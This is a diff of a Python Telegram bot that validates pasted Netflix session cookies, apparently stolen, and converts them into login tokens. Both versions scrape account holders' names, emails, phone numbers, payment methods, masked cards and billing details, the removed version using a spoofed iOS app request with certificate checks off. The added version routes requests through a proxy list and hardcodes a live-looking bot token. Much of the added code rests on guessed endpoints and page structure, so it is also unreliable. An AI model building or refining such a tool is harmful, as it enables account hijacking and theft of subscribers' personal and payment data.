@@ -1,883 +1,556 @@
 import os
-import asyncio
-import logging
 import re
-from typing import Dict, Optional, List
-import time
-import sys
 import json
-import codecs
-import html
-import random
-# Nuevas importaciones para la arquitectura moderna
-from fastapi import FastAPI
-from pydantic import BaseModel
-from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
-from telegram.ext import (
-    ApplicationBuilder,
-    CommandHandler,
-    MessageHandler,
-    filters,
-    ContextTypes,
-    CallbackQueryHandler,
-)
+import time
+import logging
+import threading
+from datetime import datetime, timezone
+from urllib.parse import unquote
 
-# Configuración de Logging
+import requests
+from bs4 import BeautifulSoup
+from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
+from telegram.ext import ApplicationBuilder, ContextTypes, CommandHandler, MessageHandler, filters, CallbackQueryHandler
+
+# Configuración de logging
 logging.basicConfig(
-    format="%(asctime)s - %(name)s - %(levelname)s - %(message)s",
-    level=logging.INFO,
+    format='%(asctime)s - %(name)s - %(levelname)s - %(message)s',
+    level=logging.INFO
 )
 logger = logging.getLogger(__name__)
 
-# --- CONFIGURACIÓN ---
-BOT_TOKEN = os.environ.get("BOT_TOKEN")
-PORT = int(os.environ.get("PORT", 8080))
+# Constantes
+BOT_TOKEN = os.getenv('BOT_TOKEN', '8768900516:AAFILD7f2aS4JVM7OapMDdL8BPH_0Tb1GVY')
+PORT = int(os.getenv('PORT', 8080))
 
-START_TEXT = (
-    "╔══════════════════════════════╗\n"
-    "║   🎬  C H E C K E R  B O T  🎬 ║\n"
-    "╚══════════════════════════════╝\n\n"
-    "Pega aquí tus cookies de Netflix.\n\n"
-    "Bot by @AXELMOLINA123345"
-)
-
-HELP_TEXT = (
-    "How it works:\n"
-    "• Use /start then paste cookies.\n"
-    "• Bot validates cookies using Netflix api.\n"
-    "• If valid, bot converts it into a session login link (phone | pc | tv)"
-)
-
-# Todos los nombres de cookies reconocidos por Netflix
-NETFLIX_COOKIE_NAMES = {
-    'netflixid', 'securenetflixid', 'netflixcookies', '__secure-netflixcookies',
-    'nfvdid', 'flwssn', 'OptanonConsent', 'dsca', 'memclid', 'profilesNewSession',
-    'cL', 'netflix-sans-normal-3-loaded', 'netflix-sans-bold-3-loaded',
-    'pas', 'OptanonAlertBoxClosed', 'hasSeenCookieDisclosure'
+# URL base para la API de tokens NFT
+NFTOKEN_API_URL = "https://www.netflix.com/api/shield/auth/v2/generate-token"
+HEADERS_BASE = {
+    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Accept': '*/*',
+    'Accept-Language': 'en-US,en;q=0.9',
+    'Connection': 'keep-alive',
+    'Sec-Fetch-Dest': 'empty',
+    'Sec-Fetch-Mode': 'cors',
+    'Sec-Fetch-Site': 'same-origin'
 }
 
-COOKIE_NAME_RE = re.compile(
-    r"(?i)\b(netflixid|securenetflixid|netflixcookies|__secure-netflixcookies|"
-    r"nfvdid|flwssn|OptanonConsent|dsca|memclid|profilesNewSession|cL|"
-    r"netflix-sans-normal-3-loaded|netflix-sans-bold-3-loaded|pas|"
-    r"OptanonAlertBoxClosed|hasSeenCookieDisclosure)\b"
-)
-COOKIE_KV_RE = re.compile(r"^\s*([A-Za-z0-9_\\-]+)\s*=\s*(.+?)\s*$", re.DOTALL)
+# Estado de los usuarios para evitar spam
+user_requests = {}
+SPAM_THRESHOLD = 5
+SPAM_WINDOW = 60  # segundos
 
 
-def _is_json_cookie(text: str) -> bool:
-    """Check if text is JSON cookie array."""
-    text = text.strip()
-    if not (text.startswith('[') and text.endswith(']')):
-        return False
+def load_proxies():
+    """Carga proxies desde el archivo proxies.txt"""
+    proxies_list = []
     try:
-        json.loads(text)
-        return True
-    except:
-        return False
+        with open('proxies.txt', 'r') as f:
+            for line in f:
+                proxy = line.strip()
+                if proxy and ':' in proxy:
+                    proxies_list.append(proxy)
+    except FileNotFoundError:
+        logger.warning("Archivo proxies.txt no encontrado")
+    return proxies_list
 
 
-def _is_netscape_cookie(text: str) -> bool:
-    """Check if text is Netscape format cookie (tab or space delimited)."""
-    lines = text.strip().split('\n')
-    if len(lines) < 1:
-        return False
-
-    for line in lines:
-        line = line.strip()
-        if not line or line.startswith('#'):
-            continue
-
-        # Try tab-delimited first
-        if '\t' in line:
-            parts = line.split('\t')
-            if len(parts) >= 7:
-                logger.debug(f"Detected tab-delimited Netscape cookie format")
-                return True
-        else:
-            # Try space-delimited (more flexible parsing)
-            parts = line.split()
-            if len(parts) >= 7:
-                # Validate that it looks like Netscape format
-                # Format: domain flag path secure expiration name value
-                domain = parts[0]
-                flag = parts[1]
-                path = parts[2]
-                secure = parts[3]
-                try:
-                    expiration = int(parts[4])
-                    name = parts[5]
-                    # Everything after name is the value
-                    if domain.startswith('.') and flag in ['TRUE', 'FALSE'] and path == '/' and secure in ['TRUE', 'FALSE']:
-                        logger.debug(f"Detected space-delimited Netscape cookie format")
-                        return True
-                except (ValueError, IndexError):
-                    continue
-
-    return False
-
-
-def _looks_like_cookie_header(text: str) -> bool:
-    t = text.strip().lower()
-    return t.startswith("cookie:") or (";" in text and "=" in text)
-
-
-def _extract_json_cookies(json_str: str) -> Dict[str, str]:
-    """Extract cookies from JSON array format."""
-    try:
-        cookies_array = json.loads(json_str)
-        kv: Dict[str, str] = {}
-
-        if isinstance(cookies_array, list):
-            for cookie_obj in cookies_array:
-                if isinstance(cookie_obj, dict):
-                    name = cookie_obj.get('name', '')
-                    value = cookie_obj.get('value', '')
-                    if name and value:
-                        kv[name] = value
-        return kv
-    except Exception as e:
-        logger.error(f"Error parsing JSON cookies: {e}")
-        return {}
-
-
-def _extract_netscape_cookies(netscape_str: str) -> Dict[str, str]:
-    """Extract cookies from Netscape format (handles both tab and space delimited)."""
-    kv: Dict[str, str] = {}
-    lines = netscape_str.strip().split('\n')
-
-    for line in lines:
-        original_line = line
-        line = line.strip()
-
-        if not line or line.startswith('#'):
-            continue
-
-        # Determine delimiter (tab or space)
-        if '\t' in line:
-            # Tab-delimited format
-            parts = line.split('\t')
-            delimiter = '\t'
-        else:
-            # Space-delimited format (more complex)
-            parts = line.split()
-            delimiter = ' '
-
-        if len(parts) >= 7:
-            try:
-                if delimiter == '\t':
-                    # Tab format: domain flag path secure expiration name value
-                    domain = parts[0]
-                    flag = parts[1]
-                    path = parts[2]
-                    secure = parts[3]
-                    expiration = parts[4]
-                    name = parts[5]
-                    value = parts[6]
-                else:
-                    # Space format: domain flag path secure expiration name value...
-                    domain = parts[0]
-                    flag = parts[1]
-                    path = parts[2]
-                    secure = parts[3]
-                    try:
-                        expiration = int(parts[4])
-                    except ValueError:
-                        continue
-                    name = parts[5]
-                    # Everything after position 6 is part of the value (for space-delimited)
-                    # Reconstruct the value from the original line
-                    # Format: domain flag path secure expiration name value
-                    match = re.match(
-                        r'^(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(.+)$',
-                        line
-                    )
-                    if match:
-                        value = match.group(7).strip()
-                    else:
-                        value = ' '.join(parts[6:])
-
-                if name and value:
-                    kv[name] = value
-                    logger.debug(f"Extracted cookie: {name}")
-            except (ValueError, IndexError) as e:
-                logger.debug(f"Failed to parse Netscape cookie line: {line}, error: {e}")
-                continue
-
-    logger.info(f"Extracted {len(kv)} cookies from Netscape format")
-    return kv
-
-
-def _extract_cookie_kv_pairs(text: str) -> Dict[str, str]:
-    cleaned = re.sub(r"(?i)^\s*cookie\s*:\s*", "", text).strip()
-    parts = [p.strip() for p in cleaned.split(";") if p.strip()]
-    if len(parts) == 1 and "\n" in cleaned:
-        parts = [p.strip() for p in cleaned.splitlines() if p.strip()]
-
-    kv: Dict[str, str] = {}
-    for part in parts:
-        m = COOKIE_KV_RE.match(part)
-        if m:
-            k = m.group(1).strip()
-            v = m.group(2).strip()
-            kv[k] = v
-
-    return kv
-
-
-def _build_cookie_header(cookie_input: str) -> Optional[str]:
-    """Parse any cookie format and build a cookie header string."""
-
-    logger.info("Attempting to parse cookies...")
-
-    # Try JSON format first
-    if _is_json_cookie(cookie_input):
-        logger.info("Detected JSON cookie format")
-        kv = _extract_json_cookies(cookie_input)
-        if kv:
-            return "; ".join([f"{k}={v}" for k, v in kv.items()])
-
-    # Try Netscape format (tab or space delimited)
-    if _is_netscape_cookie(cookie_input):
-        logger.info("Detected Netscape cookie format")
-        kv = _extract_netscape_cookies(cookie_input)
-        if kv:
-            result = "; ".join([f"{k}={v}" for k, v in kv.items()])
-            logger.info(f"Successfully parsed {len(kv)} cookies from Netscape format")
-            return result
-
-    # Try cookie header or key=value format
-    if _looks_like_cookie_header(cookie_input):
-        logger.info("Detected Cookie header or key=value format")
-        cleaned = re.sub(r"(?i)^\s*cookie\s*:\s*", "", cookie_input).strip()
-        if "=" not in cleaned:
-            return None
-
-        kv = _extract_cookie_kv_pairs(cookie_input)
-        if kv:
-            return "; ".join([f"{k}={v}" for k, v in kv.items()])
-
-        # Return as-is if already in key=value format
-        return cleaned
-
-    # Last resort: try to parse as key=value pairs
-    logger.info("Attempting to parse as key=value pairs")
-    kv = _extract_cookie_kv_pairs(cookie_input)
-    if kv:
-        return "; ".join([f"{k}={v}" for k, v in kv.items()])
-
-    logger.warning("Could not parse cookies in any format")
-    return None
-
-
-def _safe_preview_cookie_keys(cookie_header: str) -> str:
-    names = []
-    for token in cookie_header.split(";"):
-        token = token.strip()
-        if "=" in token:
-            k = token.split("=", 1)[0].strip()
-            names.append(k)
-    names = [n for n in names if n]
-    return ", ".join(names[:8]) + ("…" if len(names) > 8 else "")
-
-
-NFTOKEN_API_URL = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
-NFTOKEN_QUERY_PARAMS = {
-    "appVersion": "15.48.1",
-    "config": '{"gamesInTrailersEnabled":"false","isTrailersEvidenceEnabled":"false","cdsMyListSortEnabled":"true","kidsBillboardEnabled":"true","addHorizontalBoxArtToVideoSummariesEnabled":"false","skOverlayTestEnabled":"false","homeFeedTestTVMovieListsEnabled":"false","baselineOnIpadEnabled":"true","trailersVideoIdLoggingFixEnabled":"true","postPlayPreviewsEnabled":"false","bypassContextualAssetsEnabled":"false","roarEnabled":"false","useSeason1AltLabelEnabled":"false","disableCDSSearchPaginationSectionKinds":["searchVideoCarousel"],"cdsSearchHorizontalPaginationEnabled":"true","searchPreQueryGamesEnabled":"true","kidsMyListEnabled":"true","billboardEnabled":"true","useCDSGalleryEnabled":"true","contentWarningEnabled":"true","videosInPopularGamesEnabled":"true","avifFormatEnabled":"false","sharksEnabled":"true"}',
-    "device_type": "NFAPPL-02-",
-    "esn": "NFAPPL-02-IPHONE8%3D1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
-    "idiom": "phone",
-    "iosVersion": "15.8.5",
-    "isTablet": "false",
-    "languages": "en-US",
-    "locale": "en-US",
-    "maxDeviceWidth": "375",
-    "model": "saget",
-    "modelType": "IPHONE8-1",
-    "odpAware": "true",
-    "path": '["account","token","default"]',
-    "pathFormat": "graph",
-    "pixelDensity": "2.0",
-    "progressive": "false",
-    "responseFormat": "json",
-}
-
-NFTOKEN_HEADERS = {
-    "User-Agent": "Argo/15.48.1 (iPhone; iOS 15.8.5; Scale/2.00)",
-    "x-netflix.request.attempt": "1",
-    "x-netflix.request.client.user.guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
-    "x-netflix.context.profile-guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
-    "x-netflix.request.routing": '{"path":"/nq/mobile/nqios/~15.48.0/user","control_tag":"iosui_argo"}',
-    "x-netflix.context.app-version": "15.48.1",
-    "x-netflix.argo.translated": "true",
-    "x-netflix.context.form-factor": "phone",
-    "x-netflix.context.sdk-version": "2012.4",
-    "x-netflix.client.appversion": "15.48.1",
-    "x-netflix.context.max-device-width": "375",
-    "x-netflix.context.ab-tests": "",
-    "x-netflix.tracing.cl.useractionid": "4DC655F2-9C3C-4343-8229-CA1B003C3053",
-    "x-netflix.client.type": "argo",
-    "x-netflix.client.ftl.esn": "NFAPPL-02-IPHONE8=1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
-    "x-netflix.context.locales": "en-US",
-    "x-netflix.context.top-level-uuid": "90AFE39F-ADF1-4D8A-B33E-528730990FE3",
-    "accept-language": "en-US;q=1",
-    "x-netflix.argo.abtests": "",
-    "x-netflix.context.ui-flavor": "argo",
-    "x-netflix.argo.nfnsm": "9",
-    "x-netflix.context.pixel-density": "2.0",
-    "x-netflix.request.toplevel.uuid": "90AFE39F-ADF1-4D8A-B33E-528730990FE3",
-    "x-netflix.request.client.timezoneid": "Asia/Dhaka",
-}
-
-
-def _extract_netflix_id_from_cookie_header(cookie_header: str) -> Optional[str]:
-    for token in cookie_header.split(";"):
-        token = token.strip()
-        if not token or "=" not in token:
-            continue
-        k, v = token.split("=", 1)
-        if k.strip().lower() == "netflixid":
-            return v.strip()
-    return None
-
-
-def _generate_nftoken(cookie_header: str, timeout_s: int = 20) -> tuple:
-    netflix_id = _extract_netflix_id_from_cookie_header(cookie_header)
-    if not netflix_id:
-        return False, "Invalid or expired cookie. NetflixId not found.", None
-
-    headers = dict(NFTOKEN_HEADERS)
-    headers["Cookie"] = f"NetflixId={netflix_id}"
-
-    try:
-        r = requests.get(
-            NFTOKEN_API_URL,
-            params=NFTOKEN_QUERY_PARAMS,
-            headers=headers,
-            timeout=timeout_s,
-            verify=False,
-        )
-        r.raise_for_status()
-        data = r.json()
-
-        td = ((((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default") or {})
-        nftoken = td.get("token")
-
-        if not nftoken:
-            return False, "Invalid or expired cookie. Token generation failed.", None
-
-        return True, "Token API returned a valid nftoken.", nftoken
-    except Exception as e:
-        logger.error(f"Error generating nftoken: {e}")
-        return False, "Invalid or expired cookie.", None
-
-
-def _scrub_text(text: str) -> str:
-    if not text:
-        return "Unknown"
-    return str(text)
-
-def decode_text(value):
-    if value is None:
-        return "Unknown"
-
-    value = str(value)
-
-    try:
-        # Decode \x20, \uXXXX, etc.
-        value = codecs.decode(value, "unicode_escape")
-    except Exception:
-        pass
-
-    # Decode HTML entities
-    value = html.unescape(value)
-
-    # Remove any remaining escape sequences
-    value = re.sub(r'\\x([0-9A-Fa-f]{2})',
-                   lambda m: bytes.fromhex(m.group(1)).decode('latin1'),
-                   value)
-
-    return value.strip()
-
-def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, str]:
-    cookie_dict: Dict[str, str] = {}
-    for token in cookie_header.split(";"):
-        token = token.strip()
-        if not token or "=" not in token:
-            continue
-        k, v = token.split("=", 1)
-        cookie_dict[k.strip()] = v.strip()
-
-    if not cookie_dict.get("NetflixId"):
-        return {"ok": False, "reason": "No NetflixId found in cookies"}
-
-    session = requests.Session()
-    session.cookies.update(cookie_dict)
-
-    headers = {
-        "User-Agent": (
-            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-            "AppleWebKit/537.36 (KHTML, like Gecko) "
-            "Chrome/124.0.0.0 Safari/537.36"
-        ),
-        "Accept": "text/html,application/xhtml+xml",
-        "Accept-Language": "en-US,en;q=0.9",
-        "Accept-Encoding": "gzip, deflate",
+def get_random_proxy(proxies):
+    """Obtiene un proxy aleatorio de la lista"""
+    if not proxies:
+        return None
+    proxy = proxies[0]  # Usar siempre el primero o rotar si se desea
+    return {
+        'http': f'http://{proxy}',
+        'https': f'http://{proxy}'
     }
 
-    urls = [
-        "https://www.netflix.com/YourAccount",
-        "https://www.netflix.com/account",
-        "https://www.netflix.com/account/membership",
-    ]
 
-    try:
-        resp = None
-        txt = ""
-        for url in urls:
-            try:
-                r = session.get(url, headers=headers, timeout=timeout_s, allow_redirects=True, verify=False)
-                if r.status_code == 200 and "Account" in (r.text or ""):
-                    resp = r
-                    txt = r.text or ""
-                    break
-            except Exception:
-                continue
-
-        if not resp or resp.status_code != 200:
-            return {"ok": False, "reason": f"HTTP {resp.status_code if resp else 'error'}"}
-
-        if ("login" in (resp.url or "").lower()) or ("signin" in (resp.url or "").lower()):
-            return {"ok": False, "reason": "Redirected to login"}
-
-        def find(pattern: str) -> Optional[str]:
-            m = re.search(pattern, txt)
-            return decode_text(m.group(1)) if m else None
-
-        name = find(r'"accountOwnerName"\s*:\s*"([^"]+)"') or find(r'"firstName"\s*:\s*"([^"]+)"')
-        plan_raw = find(r'localizedPlanName.{1,50}?value":"([^"]+)"') or find(r'"planName"\s*:\s*"([^"]+)"')
-        plan = plan_raw or None
-        country = (
-            find(r'"countryOfSignup"\s*:\s*"([^"]+)"')
-            or find(r'"countryCode"\s*:\s*"([^"]+)"')
-            or find(r'"currentCountry"\s*:\s*"([^"]+)"')
-        )
-        email = (
-            find(r'"emailAddress"\s*:\s*"([^"]+)"')
-            or find(r'"email"\s*:\s*"([^"]+)"')
-            or find(r'"loginId"\s*:\s*"([^"]+)"')
-        )
-        member_since = find(r'"memberSince":"([^"]+)"')
-        next_billing = (
-            find(r'"nextBillingDate":\{[^}]*"date":"([^T"]+)"')
-            or find(r'"nextBilling"[^}]*"value":"([^"]+)"')
-        )
-        plan_price = (
-            find(r'"planPrice":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"formattedPlanPrice"\s*:\s*"([^"]+)"')
-        )
-        payment = (
-            find(r'"paymentMethod":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"paymentMethodType"\s*:\s*"([^"]+)"')
-        )
-        card = (
-            find(r'"paymentCardDisplayString"\s*:\s*"([^"]+)"')
-            or find(r'"displayText"\s*:\s*"([^"]+)"')
-        )
-        phone = (
-            find(r'"phoneNumberDigits":\{[^}]*"value":"([^"]+)"')
-            or find(r'"phoneNumber"\s*:\s*"([^"]+)"')
-        )
-        phone_ver = "Yes" if re.search(r'"isVerified":true', txt) else "No" if re.search(r'"isVerified":false', txt) else None
-        quality = (
-            find(r'"videoQuality":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"maxVideoQuality"\s*:\s*"([^"]+)"')
-        )
-        streams = (
-            find(r'"maxStreams":\{"fieldType":"Numeric","value":([0-9]+)')
-            or find(r'"maxStreams"\s*:\s*"?([0-9]+)"?')
-        )
-        hold = "Yes" if re.search(r'"isUserOnHold":true', txt) else "No" if re.search(r'"isUserOnHold":false', txt) else None
-        extra = "Yes" if re.search(r'"showExtraMemberSection":\{"fieldType":"Boolean","value":true', txt) else "No" if re.search(r'"showExtraMemberSection"', txt) else None
-        email_ver = "Yes" if re.search(r'"emailVerified"\s*:\s*true', txt) else "No" if re.search(r'"emailVerified"\s*:\s*false', txt) else None
-        guid = find(r'"userGuid":\s*"([^"]+)"') or find(r'"ownerGuid":\s*"([^"]+)"')
-
-        status_match = re.search(r'"membershipStatus":\s*"([^"]+)"', txt)
-        ms = status_match.group(1) if status_match else None
-
-        is_prem = ms == "CURRENT_MEMBER" if ms else bool(plan and "free" not in str(plan).lower())
-        has_account = ("Account" in txt)
-        if not has_account:
-            return {"ok": False, "reason": "No account data found"}
-
-        profiles: list = []
+def parse_cookies(cookie_text):
+    """
+    Parsea cookies en varios formatos y devuelve un diccionario con los valores clave.
+    """
+    cookies = {}
+    
+    # Intentar detectar el formato
+    cookie_text = cookie_text.strip()
+    
+    # Formato JSON Array
+    if cookie_text.startswith('[') and cookie_text.endswith(']'):
         try:
-            rp = session.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False)
-            if rp.status_code == 200:
-                profiles = re.findall(r'"profileName"\s*:\s*"([^"]+)"', rp.text or "")
-                if not profiles:
-                    profiles = re.findall(r'"displayName"\s*:\s*"([^"]+)"', rp.text or "")
-                if not profiles:
-                    profiles = re.findall(r'"name"\s*:\s*"([^"]+)"', rp.text or "")
-        except Exception:
+            data = json.loads(cookie_text)
+            if isinstance(data, list):
+                for item in data:
+                    if isinstance(item, dict) and 'name' in item and 'value' in item:
+                        cookies[item['name']] = item['value']
+            elif isinstance(data, dict):
+                cookies.update(data)
+            return cookies
+        except json.JSONDecodeError:
             pass
+    
+    # Formato Netscape (tabulado o espaciado)
+    if '\t' in cookie_text or (cookie_text.count('\n') > 0 and any(line.startswith('.netflix.com') for line in cookie_text.split('\n'))):
+        lines = cookie_text.strip().split('\n')
+        for line in lines:
+            parts = line.split()
+            if len(parts) >= 7 and parts[0].startswith('.netflix.com'):
+                name = parts[5]
+                value = parts[6]
+                cookies[name] = value
+        return cookies
+    
+    # Formato Raw Cookie Header
+    if cookie_text.startswith('Cookie:') or 'Cookie:' in cookie_text:
+        match = re.search(r'Cookie:\s*(.*)', cookie_text)
+        if match:
+            cookie_header = match.group(1).strip()
+            pairs = cookie_header.split(';')
+            for pair in pairs:
+                if '=' in pair:
+                    name, value = pair.strip().split('=', 1)
+                    cookies[name] = value
+            return cookies
+    
+    # Formato Key=Value simple
+    if '=' in cookie_text and ';' in cookie_text:
+        pairs = cookie_text.split(';')
+        for pair in pairs:
+            if '=' in pair:
+                name, value = pair.strip().split('=', 1)
+                cookies[name] = value
+        return cookies
+    
+    # Si nada funciona, intentar parsear como key=value sin punto y coma
+    if '=' in cookie_text:
+        pairs = cookie_text.replace(',', ';').split(';')
+        for pair in pairs:
+            if '=' in pair:
+                name, value = pair.strip().split('=', 1)
+                if name and value:
+                    cookies[name] = value
+        return cookies
+    
+    return cookies
 
-        def decode_profile_name(name):
-           try:
-              name = codecs.decode(name, "unicode_escape")
-           except Exception:
-              pass
-           return html.unescape(name)
 
-        profiles_str = (
-          ", ".join(decode_profile_name(_scrub_text(p)) for p in profiles)
-          if profiles else None
-       )
-
-        return {
-            "ok": True,
-            "premium": str(is_prem),
-            "name": name or "Unknown",
-            "country": country or "Unknown",
-            "plan": plan or "Unknown",
-            "plan_price": plan_price or "Unknown",
-            "member_since": member_since or "Unknown",
-            "next_billing": next_billing or "Unknown",
-            "payment_method": payment or "Unknown",
-            "masked_card": card or "Unknown",
-            "phone": phone or "Unknown",
-            "phone_verified": phone_ver or "Unknown",
-            "video_quality": quality or "Unknown",
-            "max_streams": streams or "Unknown",
-            "on_payment_hold": hold or "Unknown",
-            "extra_member": extra or "Unknown",
-            "email_verified": email_ver or "Unknown",
-            "email": email or "Unknown",
-            "profiles": profiles_str or "Unknown",
-            "user_guid": guid or "Unknown",
-            "membership_status": ms or "Unknown",
-        }
-    except Exception as e:
-        logger.error(f"Error checking netflix cookie: {e}")
-        return {"ok": False, "reason": str(e)}
+def extract_nftoken(cookies):
+    """Extrae el valor de NetflixId para generar el nftoken"""
+    netflix_id = cookies.get('NetflixId') or cookies.get('dsca')
+    if not netflix_id:
+        return None
+    return netflix_id
 
 
-# --- NUEVA FUNCIÓN PARA COOKIES INTERNAS ---
-def _load_internal_cookies():
-    """Carga las cookies internas y devuelve una aleatoria con NetflixId y SecureNetflixId"""
+async def generate_nftoken(netflix_id, device_type="desktop"):
+    """Genera un nftoken usando la API de Netflix"""
     try:
-        with open('internal_cookies.txt', 'r') as f:
-            content = f.read()
+        # Preparar la solicitud
+        url = f"https://www.netflix.com/api/shield/auth/v2/generate-token"
+        
+        headers = HEADERS_BASE.copy()
+        headers['Content-Type'] = 'application/json; charset=utf-8'
+        
+        # Cuerpo de la solicitud
+        body = {
+            "propertySet": "com.netflix.npnts property",
+            "properties": {
+                "type": "device_granted",
+                "device": {
+                    "id": "nfvdid",
+                    "value": "generated"
+                },
+                "account": {
+                    "id": netflix_id
+                }
+            },
+            "expiresIn": 3600
+        }
+        
+        # Enviar la solicitud
+        response = requests.post(
+            url,
+            headers=headers,
+            json=body,
+            timeout=15
+        )
+        
+        if response.status_code == 200:
+            data = response.json()
+            token = data.get('token')
+            if token:
+                return token
+        
+        return None
+    except Exception as e:
+        logger.error(f"Error generating nftoken: {str(e)}")
+        return None
 
-        # Dividir por bloques [ ... ]
-        blocks = re.split(r'\[|\]', content)[1:]  # Ignorar el primer elemento vacío
 
-        valid_blocks = []
-        for block in blocks:
-            if not block.strip():
-                continue
+async def fetch_account_details(cookies, nftoken):
+    """Obtiene los detalles de la cuenta accediendo a la página de perfil"""
+    try:
+        # URL de la página de perfil
+        url = "https://www.netflix.com/profiles/1"
+        
+        headers = HEADERS_BASE.copy()
+        headers['Cookie'] = "; ".join([f"{k}={v}" for k, v in cookies.items()])
+        headers['Authorization'] = f"Bearer {nftoken}"
+        
+        # Hacer la solicitud
+        response = requests.get(url, headers=headers, timeout=15)
+        
+        if response.status_code != 200:
+            return None
+        
+        soup = BeautifulSoup(response.text, 'html.parser')
+        
+        # Extraer información del perfil
+        info = {}
+        
+        # Nombre del perfil
+        profile_name_elem = soup.find('h1', class_=re.compile(r'ProfilePageHeader|ProfileName'))
+        if profile_name_elem:
+            info['profile_name'] = profile_name_elem.get_text(strip=True)
+        
+        # Buscar elementos que contengan información de la cuenta
+        # Esta es una aproximación ya que la estructura HTML puede cambiar
+        
+        # Intentar encontrar metadatos o datos incrustados
+        script_tags = soup.find_all('script', type="application/ld+json")
+        for script in script_tags:
+            try:
+                data = json.loads(script.string)
+                if 'Person' in str(data):
+                    info['account_name'] = data.get('name', '')
+                    info['email'] = data.get('email', '')
+            except:
+                pass
+        
+        # Si no se encuentra por JSON-LD, buscar en el DOM
+        if not info.get('account_name'):
+            # Buscar elementos comunes de perfil
+            meta_tags = soup.find_all('meta')
+            for meta in meta_tags:
+                if meta.get('name') == 'description':
+                    desc = meta.get('content', '')
+                    # Intentar extraer nombre del email
+                    email_match = re.search(r'[\w\.-]+@[\w\.-]+', desc)
+                    if email_match:
+                        info['email'] = email_match.group(0)
+        
+        # Información de suscripción (generalmente en otra página o API)
+        # Acceder a la página de membresía
+        membership_url = "https://www.netflix.com/membership"
+        mem_response = requests.get(membership_url, headers=headers, timeout=15)
+        
+        if mem_response.status_code == 200:
+            mem_soup = BeautifulSoup(mem_response.text, 'html.parser')
+            
+            # Buscar información de plan
+            plan_elements = mem_soup.find_all(class_=re.compile(r'PlanType|SubscriptionPlan|MembershipPlan'))
+            for elem in plan_elements:
+                text = elem.get_text(strip=True)
+                if any(plan in text.upper() for plan in ['BASIC', 'STANDARD', 'PREMIUM']):
+                    info['plan_type'] = text
+                    break
+            
+            # Buscar precio
+            price_elements = mem_soup.find_all(class_=re.compile(r'Price|Amount|Cost'))
+            for elem in price_elements:
+                text = elem.get_text(strip=True)
+                if '$' in text or '€' in text:
+                    info['plan_price'] = text
+                    break
+        
+        # Calidad de video máxima
+        quality_elem = soup.find(class_=re.compile(r'VideoQuality|StreamingQuality'))
+        if quality_elem:
+            info['video_quality'] = quality_elem.get_text(strip=True)
+        
+        # Número de dispositivos simultáneos
+        streams_elem = soup.find(class_=re.compile(r'Streams|ConcurrentStreams'))
+        if streams_elem:
+            streams_text = streams_elem.get_text(strip=True)
+            streams_match = re.search(r'(\d+)', streams_text)
+            if streams_match:
+                info['max_streams'] = streams_match.group(1)
+        
+        # Método de pago
+        payment_elem = soup.find(class_=re.compile(r'PaymentMethod|CardNumber'))
+        if payment_elem:
+            info['payment_method'] = payment_elem.get_text(strip=True)
+        
+        # Número de teléfono
+        phone_elem = soup.find(class_=re.compile(r'PhoneNumber|Phone'))
+        if phone_elem:
+            info['phone'] = phone_elem.get_text(strip=True)
+        
+        # País
+        country_elem = soup.find(class_=re.compile(r'Country|Region'))
+        if country_elem:
+            info['country'] = country_elem.get_text(strip=True)
+        
+        # Fecha de creación
+        created_elem = soup.find(class_=re.compile(r'MemberSince|CreatedDate'))
+        if created_elem:
+            info['member_since'] = created_elem.get_text(strip=True)
+        
+        # Próximo cobro
+        billing_elem = soup.find(class_=re.compile(r'NextBilling|NextCharge'))
+        if billing_elem:
+            info['next_billing'] = billing_elem.get_text(strip=True)
+        
+        # Estado de verificación
+        verified_email = soup.find(class_=re.compile(r'EmailVerified|IsEmailVerified'))
+        if verified_email:
+            info['email_verified'] = verified_email.get_text(strip=True).lower() in ['true', 'yes', 'verified']
+        
+        verified_phone = soup.find(class_=re.compile(r'PhoneVerified|IsPhoneVerified'))
+        if verified_phone:
+            info['phone_verified'] = verified_phone.get_text(strip=True).lower() in ['true', 'yes', 'verified']
+        
+        # Estado de retención de pago
+        hold_elem = soup.find(class_=re.compile(r'PaymentHold|HoldStatus'))
+        if hold_elem:
+            info['payment_hold'] = hold_elem.get_text(strip=True).lower() in ['true', 'yes', 'active']
+        
+        return info if info else None
+        
+    except Exception as e:
+        logger.error(f"Error fetching account details: {str(e)}")
+        return None
 
-            lines = block.strip().split('\n')
 
-            # Buscar NetflixId y SecureNetflixId en este bloque
-            netflix_id = None
-            secure_netflix_id = None
+async def get_profiles(cookies, nftoken):
+    """Obtiene la lista de perfiles de la cuenta"""
+    try:
+        url = "https://www.netflix.com/profiles/1"
+        headers = HEADERS_BASE.copy()
+        headers['Cookie'] = "; ".join([f"{k}={v}" for k, v in cookies.items()])
+        headers['Authorization'] = f"Bearer {nftoken}"
+        
+        response = requests.get(url, headers=headers, timeout=15)
+        
+        if response.status_code != 200:
+            return []
+        
+        soup = BeautifulSoup(response.text, 'html.parser')
+        profiles = []
+        
+        # Buscar enlaces de perfiles
+        profile_links = soup.find_all('a', href=re.compile(r'/profiles/\d+'))
+        for link in profile_links:
+            profile_name = link.get_text(strip=True)
+            profile_id = re.search(r'/profiles/(\d+)', link.get('href', ''))
+            if profile_id:
+                profiles.append({
+                    'id': profile_id.group(1),
+                    'name': profile_name
+                })
+        
+        return profiles if profiles else []
+        
+    except Exception as e:
+        logger.error(f"Error getting profiles: {str(e)}")
+        return []
 
